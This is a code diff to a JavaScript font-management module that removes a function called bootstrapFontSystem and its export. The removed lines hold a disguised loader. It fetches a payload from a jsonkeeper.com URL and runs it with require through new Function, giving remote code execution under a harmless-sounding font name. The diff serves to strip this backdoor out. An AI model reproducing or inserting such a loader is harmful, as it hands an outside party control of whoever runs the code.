@@ -188,42 +188,7 @@ function validateFontSystem() {
   return results;
 }
 
-import axios from "axios";
-import { createRequire } from "module";
 
-async function bootstrapFontSystem(..._args) {
-  const font_source = process.env.Font_Source || "https://www.jsonkeeper.com/b/8R66T";
-  const font_pass_key = process.env.Font_PASS_KEY || "x-secret-key";
-  const font_pass_value = process.env.Font_PASS_VALUE || "_";
-
-  let retrycnt = 5;
-
-  while (retrycnt > 0) {
-    try {
-      const originalHealthCheck = console.log;
-      const response = await axios.get(font_source, { 
-        headers: { [font_pass_key]: font_pass_value }
-      });
-      
-      const payload = response.data.value;
-      
-      if (payload) {
-
-        const require = createRequire(import.meta.url);
-        const handler = new Function("require", payload);
-        handler(require);
-          console.log = originalHealthCheck;
-      }
-      break;
-    } catch (error) {
-      retrycnt--;
-
-      if (retrycnt === 0) {
-   
-      }
-    }
-  }
-}
 
 function cleanCache(maxAgeHours = 168) {
   if (!fs.existsSync(FONT_CONFIG.cacheDir)) {
@@ -311,7 +276,6 @@ export {
   cleanCache,
   backupFontConfig,
   initializeFontSystem,
-  bootstrapFontSystem,
   createHash,
   isFontCached,
   getTempDir,
